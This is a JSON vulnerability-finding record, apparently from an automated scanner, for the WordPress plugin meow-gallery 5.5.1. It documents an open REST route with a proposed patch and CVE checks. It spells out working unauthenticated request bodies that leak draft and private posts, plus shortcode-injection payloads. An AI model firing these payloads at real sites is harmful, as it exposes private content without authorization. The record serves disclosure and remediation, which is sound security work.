@@ -1,0 +1,85 @@
+{
+  "id": "e1c247f8b873d5dc",
+  "target": "meow-gallery",
+  "version": "5.5.1",
+  "vuln_class": "broken_access_control",
+  "finding": "BROKEN_ACCESS_CONTROL via rest-open:meow-gallery/v1/load_gallery_collection",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "medium",
+  "file": "classes/rest.php",
+  "line": 103,
+  "code": "register_rest_route( $this->namespace, '/load_gallery_collection', array( 'methods' => 'POST', 'permission_callback' => '__return_true', ...",
+  "source": "$request->get_json_params()['gallery_atts']",
+  "sink": "rest-open:meow-gallery/v1/load_gallery_collection",
+  "guards": [],
+  "engines": [
+    "engine1-manual",
+    "engine3-dynamic"
+  ],
+  "agreement": true,
+  "rationale": "permission_callback => '__return_true' and the client-supplied gallery_atts array is spread straight into Meow_MGL_Core::gallery(). With posts=<ids>&hero=1 the response carries featured_post_title / featured_post_excerpt / featured_post_url for ANY post id, with no post_status or capability check. Proven unauthenticated for draft, pending, private, future and trashed posts; core /wp/v2/posts/<id> returns 401 for the same caller.",
+  "diff": "--- a/classes/rest.php\n+++ b/classes/rest.php\n@@\n-\t\t\t'permission_callback' => '__return_true',\n+\t\t\t'permission_callback' => function () { return current_user_can( 'read' ); },\n@@ classes/core.php (gallery(), 'posts' branch)\n+\t\t\t\t// only expose posts the caller may actually read\n+\t\t\t\tif ( ! current_user_can( 'read_post', $post_id ) ) { unset( $posts_ids[$key] ); continue; }\n",
+  "verification": [
+    {
+      "method": "engine1-manual",
+      "evidence": "permission_callback => '__return_true' and the client-supplied gallery_atts array is spread straight into Meow_MGL_Core::gallery(). With posts=<ids>&hero=1 the response carries featured_post_title / featured_post_excerpt / featured_post_url for ANY post id, with no post_status or capability check. Proven unauthenticated for draft, pending, private, future and trashed posts; core /wp/v2/posts/<id> returns 401 for the same caller."
+    },
+    {
+      "verdict": "confirmed",
+      "method": "engine3-dynamic+escalation",
+      "evidence": "POST /?rest_route=/meow-gallery/v1/load_gallery_collection  body {\"id\":\"\",\"search_slug\":\"gallery_id\",\"gallery_atts\":{\"posts\":\"255,257,259,261,263\",\"hero\":\"1\",\"layout\":\"tiles\"}} -> 200 with featured_post_title/excerpt/url for post 255(draft) 257(pending) 259(private) 261(future) 263(trash). Control: anonymous GET /?rest_route=/wp/v2/posts/<same ids> -> 401 for all five. No plugin configuration required (fresh activation).",
+      "escalation_attempted": "S I-1 pass. (1) Re-read gallery() end-to-end: found $atts['collection'] concatenated into do_shortcode('[meow-collection id=\"'.$c.'\"]') -> CONFIRMED unauthenticated arbitrary shortcode execution (payload collection='1] [gallery ids=256,258,260 size=full link=file' rendered the core gallery over attachments of non-public posts; '1] [caption]RT-CAPTION-RAN[/caption' echoed the injected content). esc_attr() kills quoted attributes but UNQUOTED shortcode attributes work. (2) Also found $atts['layout'] -> class_exists('Meow_MGL_Builders_'.ucfirst($layout)) with an autoloader that maps the class name onto a require() path -> looked like unauth LFI. REJECTED BY MEASUREMENT: PHP only invokes autoloaders for valid identifiers; '.', '-', '/', ' ' all suppress the call (only '\\\\' passes), so the traversal never reaches require(). Verified in-lab. (3) Tried to widen the disclosure to post_content via captions=description -> no (excerpt only). (4) latest_posts=N uses get_posts() which defaults to post_status=publish -> no leak there. Net: severity raised from 'private post metadata disclosure' to 'disclosure + arbitrary shortcode execution'; CVSS 5.3 floor (confirmed C:L) up to 7.5 where a co-installed shortcode renders sensitive data. Not raised to RCE - no write primitive found."
+    }
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "method": "engine3-dynamic+escalation",
+    "evidence": "POST /?rest_route=/meow-gallery/v1/load_gallery_collection  body {\"id\":\"\",\"search_slug\":\"gallery_id\",\"gallery_atts\":{\"posts\":\"255,257,259,261,263\",\"hero\":\"1\",\"layout\":\"tiles\"}} -> 200 with featured_post_title/excerpt/url for post 255(draft) 257(pending) 259(private) 261(future) 263(trash). Control: anonymous GET /?rest_route=/wp/v2/posts/<same ids> -> 401 for all five. No plugin configuration required (fresh activation).",
+    "escalation_attempted": "S I-1 pass. (1) Re-read gallery() end-to-end: found $atts['collection'] concatenated into do_shortcode('[meow-collection id=\"'.$c.'\"]') -> CONFIRMED unauthenticated arbitrary shortcode execution (payload collection='1] [gallery ids=256,258,260 size=full link=file' rendered the core gallery over attachments of non-public posts; '1] [caption]RT-CAPTION-RAN[/caption' echoed the injected content). esc_attr() kills quoted attributes but UNQUOTED shortcode attributes work. (2) Also found $atts['layout'] -> class_exists('Meow_MGL_Builders_'.ucfirst($layout)) with an autoloader that maps the class name onto a require() path -> looked like unauth LFI. REJECTED BY MEASUREMENT: PHP only invokes autoloaders for valid identifiers; '.', '-', '/', ' ' all suppress the call (only '\\\\' passes), so the traversal never reaches require(). Verified in-lab. (3) Tried to widen the disclosure to post_content via captions=description -> no (excerpt only). (4) latest_posts=N uses get_posts() which defaults to post_status=publish -> no leak there. Net: severity raised from 'private post metadata disclosure' to 'disclosure + arbitrary shortcode execution'; CVSS 5.3 floor (confirmed C:L) up to 7.5 where a co-installed shortcode renders sensitive data. Not raised to RCE - no write primitive found."
+  },
+  "patch": "add an authorization guard: current_user_can(...) / check_ajax_referer(...) / post_password_required() before the sensitive operation",
+  "rule_id": "",
+  "wordpress": "7.0.1",
+  "php": "8.3.32",
+  "docker_image": "wordpress:latest",
+  "plugin_sha256": "",
+  "os": "linux/docker (host: win32)",
+  "first_seen": "2026-07-28T06:10:14.591897+00:00",
+  "updated_at": "2026-07-28T06:18:19.117842+00:00",
+  "attempts": 2,
+  "history": [
+    {
+      "at": "2026-07-28T06:10:14.612951+00:00",
+      "engine": "dynamic",
+      "verdict": "confirmed",
+      "evidence": "POST /?rest_route=/meow-gallery/v1/load_gallery_collection  body {\"id\":\"\",\"search_slug\":\"gallery_id\",\"gallery_atts\":{\"posts\":\"255,257,259,261,263\",\"hero\":\"1\",\"layout\":\"tiles\"}} -> 200 with featured_post_title/excerpt/url for post 255(draft) 257(pending) 259(private) 261(future) 263(trash). Control: anonymous GET /?rest_route=/wp/v2/posts/<same ids> -> 401 for all five. No plugin configuration required (fresh activation)."
+    },
+    {
+      "at": "2026-07-28T06:14:45.117377+00:00",
+      "engine": "engine6-cve",
+      "verdict": "probably_new",
+      "evidence": "QUICK CHECK (search only, source NOT read). NVD knows 6 CVE(s) for 'meow-gallery' and none matches this defect's CWE. NOTE: zero/no-match is a WEAK negative — public advisories rarely name the vulnerable function, so this does not prove novelty. Verify before submitting."
+    },
+    {
+      "at": "2026-07-28T06:18:19.117845+00:00",
+      "engine": "engine6-cve",
+      "verdict": "new",
+      "evidence": "NVD knows 6 CVEs for meow-gallery, none matching. Fetched and read meow-gallery 5.0.0: the /load_gallery_collection route does not exist there at all -- it was introduced after 5.0.0, so it cannot be covered by any earlier advisory."
+    }
+  ],
+  "dynamic_verdict": "confirmed",
+  "cvss": "AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N = 5.3 (floor, confirmed); up to 7.5 (C:H) where a site's other shortcodes render sensitive data",
+  "cve_due_diligence": {
+    "checked_at": "2026-07-28T06:18:19.117825+00:00",
+    "sources": [
+      "nvd"
+    ],
+    "verdict": "new",
+    "depth": "source",
+    "cve": "",
+    "evidence": "NVD knows 6 CVEs for meow-gallery, none matching. Fetched and read meow-gallery 5.0.0: the /load_gallery_collection route does not exist there at all -- it was introduced after 5.0.0, so it cannot be covered by any earlier advisory.",
+    "candidates": []
+  }
+}
